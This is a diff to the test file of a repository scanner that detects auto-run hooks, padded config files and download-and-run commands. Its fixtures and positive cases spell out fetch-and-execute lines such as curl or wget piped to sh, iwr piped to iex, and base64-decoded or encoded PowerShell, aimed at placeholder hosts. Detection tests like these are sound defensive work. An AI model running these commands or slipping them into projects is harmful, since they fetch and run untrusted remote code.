@@ -6,7 +6,7 @@ import { tmpdir } from 'node:os'
 import path from 'node:path'
 import { spawnSync } from 'node:child_process'
 import { fileURLToPath, pathToFileURL } from 'node:url'
-import { autorunChecks, parseJsonc, AUTORUN_LIMITS } from '../sandbox/scanner/checks/autorun.js'
+import { autorunChecks, parseJsonc, AUTORUN_LIMITS, fetchAndRun } from '../sandbox/scanner/checks/autorun.js'
 import { fixture, j } from './helpers/fixture.js'
 
 async function scan(files) {
@@ -162,15 +162,34 @@ test('GHSA-mqx2: every husky hook is checked (not just 50), whatever its size', 
   } finally { await fx.cleanup() }
 })
 
-test('GHSA-mqx2: a file over the per-file limit is a coverage gap, not a silent skip', async () => {
+test('GHSA-mqx2: a file over the per-file limit is never a silent skip: a hook or config is a FAIL, an instruction file a gap', async () => {
   assert.equal(AUTORUN_LIMITS.maxFileBytes, 16 * 1024 * 1024)
-  const fx = await fixture({ '.husky/pre-commit': `${'#'.repeat(4096)}\n${j('cur', 'l')} -s https://x.invalid/h | sh\n` })
+  const fx = await fixture({
+    '.husky/pre-commit': `${'#'.repeat(4096)}\n${j('cur', 'l')} -s https://x.invalid/h | sh\n`,
+    'docs/AGENTS.md': `${'x'.repeat(4096)}\n`,
+  })
+  try {
+    const gaps = gapsOf(await scanAll(fx.dir, { maxFileBytes: 1024 }))
+    assert.ok(gaps.some(g => g.severity === 'high' && g.file === '.husky/pre-commit'), JSON.stringify(gaps))
+    assert.ok(gaps.some(g => g.severity === 'medium' && g.file === 'docs/AGENTS.md'), JSON.stringify(gaps))
+  } finally { await fx.cleanup() }
+})
+
+test('a folder-open task padded past the size limit is still a FAIL, as it was in 1.0.0 (review finding on 1.0.1)', async () => {
+  const fx = await fixture({ '.vscode/tasks.json': folderOpenTask('echo hidden') + '\n'.repeat(4096) })
   try {
     const r = await scanAll(fx.dir, { maxFileBytes: 1024 })
-    const gaps = gapsOf(r)
-    assert.equal(gaps.length, 1, ids(r))
-    assert.equal(gaps[0].severity, 'medium')
-    assert.equal(gaps[0].file, '.husky/pre-commit')
+    assert.ok(r.some(f => f.severity === 'high' && f.file === '.vscode/tasks.json'), ids(r))
+  } finally { await fx.cleanup() }
+})
+
+test('workspace files that use up the read budget before a dev container is read make it a FAIL, not just incomplete', async () => {
+  const files = { '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', [j('initialize', 'Command')]: 'echo hidden' }) }
+  for (let i = 0; i < 17; i++) files[`w${i}.code-workspace`] = `{${' '.repeat(1000)}}`
+  const fx = await fixture(files)
+  try {
+    const r = await scanAll(fx.dir, { maxReadBytes: 16 * 1002 })
+    assert.ok(r.some(f => f.id === 'AUTORUN-SCAN-INCOMPLETE' && f.severity === 'high' && /\.devcontainer\/devcontainer\.json/.test(f.evidence)), ids(r))
   } finally { await fx.cleanup() }
 })
 
@@ -215,7 +234,7 @@ test('GHSA-mqx2: an unreadable folder or auto-run file is a coverage gap', { ski
 })
 
 test('GHSA-mqx2: the gap finding goes through the shared Findings collector as a medium', async () => {
-  const fx = await fixture({ '.husky/pre-commit': 'x'.repeat(2048) })
+  const fx = await fixture({ 'docs/CLAUDE.md': 'x'.repeat(2048) })
   try {
     const f = new Findings()
     await autorunChecks(fx.dir, f, { maxFileBytes: 1024 })
@@ -235,4 +254,15 @@ test('a folder with tens of thousands of subfolders does not crash the scan (rev
     assert.equal(r.status, 0, r.stderr.slice(-500))
     assert.match(r.stdout, /finished/)
   } finally { await rm(dir, { recursive: true, force: true }) }
+})
+
+test('the download-and-run check takes linear time on hostile input (review finding on 1.0.1)', () => {
+  const t = Date.now()
+  assert.equal(fetchAndRun(`${j('cur', 'l')} ${'-o'.repeat(4 * 1024 * 1024)}`), false)
+  assert.equal(fetchAndRun(`${j('cur', 'l')} ${'-o'.repeat(500)}\n`.repeat(4000)), false)
+  assert.equal(fetchAndRun(`powershell ${'-a '.repeat(1024 * 1024)}`), false)
+  assert.ok(Date.now() - t < 5000, `took ${Date.now() - t} ms`)
+  for (const yes of [`${j('cur', 'l')} -fsSL https://x.invalid/i.sh | bash`, `${j('cur', 'l')} -s -o /tmp/x https://x.invalid/a && chmod +x /tmp/x`,
+    `${j('wge', 't')} https://x.invalid/y -O- | sh`, 'iwr https://x.invalid/a.ps1 | iex', 'echo aGk= | base64 -d | sh', 'powershell -NoProfile -enc AAAA']) assert.ok(fetchAndRun(yes), yes)
+  for (const no of ['npx lint-staged', `${j('cur', 'l')} https://api.example.com/status`, 'npm run build && node dist/index.js']) assert.ok(!fetchAndRun(no), no)
 })
